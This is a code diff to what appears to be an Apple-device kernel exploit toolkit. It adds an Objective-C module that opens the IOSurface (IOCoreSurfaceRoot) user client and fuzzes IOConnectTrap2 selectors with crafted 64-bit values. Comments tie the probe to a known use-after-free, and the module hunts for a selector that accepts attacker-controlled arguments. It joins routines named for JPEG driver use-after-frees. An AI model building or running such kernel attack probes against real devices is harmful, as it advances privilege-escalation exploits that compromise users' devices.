@@ -3461,6 +3461,73 @@ NSString *ModTrapProbe(void) {
     return out;
 }
 
+// ---- IOCoreSurfaceRoot via IOConnectTrap2 ----------------------------------
+// The trap probe found the one client where IOConnectTrap2 actually
+// discriminates: IOCoreSurfaceRoot answers sel=6 and sel=7 with 0xe00002bf and
+// everything else with kr=0, while AppleJPEGDriver, AppleKeyStore,
+// AppleM2ScalerCSCDriver, ANEDriverRoot and AppleCLCD2 answer kr=0 for all 64
+// selectors (which looks like the trap path being ignored rather than worked).
+//
+// IOCoreSurfaceRoot is the IOSurface service - the family with a known UAF
+// (CVE-2026-64788) - and IOConnectTrap2 hands the driver two raw 64-bit scalars
+// with no struct marshalling at all, so a selector that reads them gets a fully
+// controlled value.  This sweeps selectors 0..255 with several argument pairs
+// and reports every code that is neither kr=0 nor the 0xe00002bf we already
+// know about.
+NSString *ModSurfaceTrap(void) {
+    NSMutableString *out = [NSMutableString string];
+    IOConnectTrap2_fn trap2 = (IOConnectTrap2_fn)dlsym(RTLD_DEFAULT,
+                                                       "IOConnectTrap2");
+    if (!trap2) { [out appendString:@"IOConnectTrap2 not resolvable\n"]; return out; }
+
+    io_connect_t c = 0;
+    int r = openUserClient("IOCoreSurfaceRoot", 0, &c);
+    if (r != 0) { [out appendFormat:@"IOCoreSurfaceRoot: not openable (kr=%#x)\n", r]; return out; }
+    [out appendString:@"IOCoreSurfaceRoot type=0: OPEN - trap2 argument hunt\n"];
+
+    struct { uint64_t a, b; const char *lbl; } args[] = {
+        {0, 0, "0,0"}, {1, 0, "1,0"}, {0, 1, "0,1"}, {1, 1, "1,1"},
+        {0xffffffffffffffffULL, 0, "-1,0"},
+        {0x4141414141414141ULL, 0x4242424242424242ULL, "A,B"},
+        {0x1000, 0x1000, "0x1000,0x1000"},
+        {0x10000, 0, "0x10000,0"},
+        {0x7fffffff, 0, "0x7fffffff,0"},
+    };
+    const int na = 9;
+
+    int interesting = 0;
+    for (uint32_t sel = 0; sel < 256; sel++) {
+        for (int ai = 0; ai < na; ai++) {
+            kern_return_t kr = trap2(c, sel, args[ai].a, args[ai].b);
+            if (kr == KERN_SUCCESS || kr == 0xe00002bf) continue;
+            interesting++;
+            [out appendFormat:@"  sel=%3u args=%-18s kr=%#x\n",
+                sel, args[ai].lbl, kr];
+            if (interesting > 200) { IOServiceClose(c); return out; }
+        }
+    }
+    [out appendFormat:@"interesting (not kr=0, not 0xe00002bf): %d\n", interesting];
+
+    // and sel=6/7, which answered 0xe00002bf, with a range of arguments to see
+    // whether any value gets past it
+    [out appendString:@"sel 6/7 argument range:\n"];
+    const uint64_t vals[] = {0, 1, 2, 4, 8, 0x10, 0x20, 0x40, 0x80, 0x100,
+                             0x1000, 0x10000, 0x100000, 0x1000000,
+                             0x100000000ULL, 0xffffffffffffffffULL};
+    for (int si = 0; si < 2; si++) {
+        uint32_t sel = (si == 0) ? 6 : 7;
+        for (int vi = 0; vi < 16; vi++) {
+            kern_return_t kr = trap2(c, sel, vals[vi], vals[vi]);
+            if (kr != 0xe00002bf)
+                [out appendFormat:@"  sel=%u arg=%#llx -> kr=%#x\n",
+                    sel, (unsigned long long)vals[vi], kr];
+        }
+    }
+    IOServiceClose(c);
+    [out appendString:@"surface trap done\n"];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -3521,6 +3588,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"camera prime"])       return ModJPEGCameraPrime();
     if ([name hasPrefix:@"jpeg uaf6"])          return ModJPEGUAF6();
     if ([name hasPrefix:@"trap probe"])         return ModTrapProbe();
+    if ([name hasPrefix:@"surface trap"])       return ModSurfaceTrap();
     if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
     if ([name hasPrefix:@"jpeg sync"])          return ModJPEGSyncProbe();
     if ([name hasPrefix:@"jpeg stall"])         return ModJPEGStallHunt();
